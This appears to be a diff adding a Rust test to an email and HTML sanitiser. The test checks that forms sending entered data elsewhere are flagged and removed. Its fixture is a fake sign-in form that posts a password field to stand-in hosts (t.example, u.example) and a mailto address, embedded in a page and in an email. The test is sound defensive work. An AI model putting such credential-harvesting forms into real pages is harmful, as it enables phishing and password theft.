@@ -321,3 +321,48 @@ fn a_tag_in_pieces_is_seen() {
     let clean = String::from_utf8(clean).unwrap();
     assert!(!clean.contains("a()") && clean.contains("Hi"), "{clean}");
 }
+
+/// A page with a false sign-in, attached to a mail, sends the password to whoever made it.
+#[test]
+fn a_form_cannot_send_what_people_enter_to_somebody_else() {
+    let page = "<html><body><form action=\"https://t.example/login\" method=\"post\">\
+                <input name=\"p\" type=\"password\"><button formaction=\"//u.example/2\">Go</button></form>\
+                <form action=\"MailTo:x@t.example\"><input name=\"q\"></form>\
+                <form action=\"/search\"><input name=\"s\"></form>\
+                <a href=\"https://ok.example/\">A link</a></body></html>";
+    let mail = format!("From: a@x.test\r\nTo: b@x.test\r\nSubject: Hi\r\nContent-Type: text/html\r\n\r\n{page}\r\n");
+    for (name, content) in [("invoice.html", page), ("saved.eml", mail.as_str())] {
+        let (report, clean) = clean_with(content.as_bytes(), name, &CdrPolicy::default());
+        assert!(
+            report
+                .sanitisation_items
+                .iter()
+                .any(|it| it.code == "HTML-FORM"),
+            "{report:?}"
+        );
+        let clean = String::from_utf8_lossy(&clean).into_owned();
+        // Mails are written again in Base64.
+        let clean = match clean.split_once("base64\r\n\r\n") {
+            Some((_, body)) => {
+                use base64::Engine as _;
+                let body: String = body.split_whitespace().collect();
+                let body = base64::engine::general_purpose::STANDARD
+                    .decode(body)
+                    .unwrap();
+                String::from_utf8(body).unwrap()
+            }
+            None => clean,
+        };
+        for gone in ["t.example", "u.example"] {
+            assert!(!clean.contains(gone), "{name}: {clean}");
+        }
+        assert!(
+            clean.contains("/search") && clean.contains("ok.example"),
+            "{name}: {clean}"
+        );
+    }
+    let mut policy = CdrPolicy::default();
+    policy.html_svg.forms = PolicyAction::Allow;
+    let (_, kept) = clean_with(page.as_bytes(), "page.html", &policy);
+    assert!(String::from_utf8_lossy(&kept).contains("https://t.example/login"));
+}
